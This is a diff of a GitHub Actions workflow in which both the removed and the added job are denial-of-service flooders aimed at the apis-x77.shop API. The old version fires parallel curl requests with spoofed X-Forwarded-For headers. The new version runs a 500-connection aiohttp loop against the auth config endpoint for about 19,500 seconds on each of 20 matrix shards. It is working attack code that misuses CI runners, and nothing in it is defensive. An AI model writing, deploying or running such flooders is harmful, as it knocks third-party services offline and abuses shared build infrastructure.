@@ -1,4 +1,4 @@
-name: x77
+name: vol
 on:
   workflow_dispatch:
 jobs:
@@ -11,16 +11,22 @@ jobs:
         shard: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
     steps:
       - run: |
-          end=$((SECONDS+19500))
-          while [ $SECONDS -lt $end ]; do
-            for i in $(seq 1 60); do
-              case $(( ${{ matrix.shard }} % 3 )) in
-                0) R="https://apis-x77.shop/api/downloads/play?url=https://youtu.be/cE4PzMonikc" ;;
-                1) R="https://apis-x77.shop/api/downloads/ytsearch?q=grilos$RANDOM" ;;
-                2) R="https://apis-x77.shop/api/downloads/play?url=https://youtu.be/cE4PzMonikc" ;;
-              esac
-              curl -s -o /dev/null -m 45 -A 'Mozilla/5.0' \
-                -H "X-Forwarded-For: 10.$((RANDOM%250)).$((RANDOM%250)).$((RANDOM%250))" "$R" &
-            done
-            wait
-          done
+          cat > v.py <<'PY'
+          import asyncio, aiohttp
+          T="https://apis-x77.shop/api/auth/config"
+          C=500
+          H={"User-Agent":"Mozilla/5.0","Accept":"application/json"}
+          async def one(s):
+              while True:
+                  try:
+                      async with s.get(T,headers=H,timeout=aiohttp.ClientTimeout(total=20)) as r:
+                          await r.read()
+                  except Exception: pass
+          async def main():
+              c=aiohttp.TCPConnector(limit=C,keepalive_timeout=90)
+              async with aiohttp.ClientSession(connector=c) as s:
+                  await asyncio.gather(*[one(s) for _ in range(C)])
+          asyncio.run(main())
+          PY
+          pip install -q aiohttp
+          timeout 19500 python3 v.py
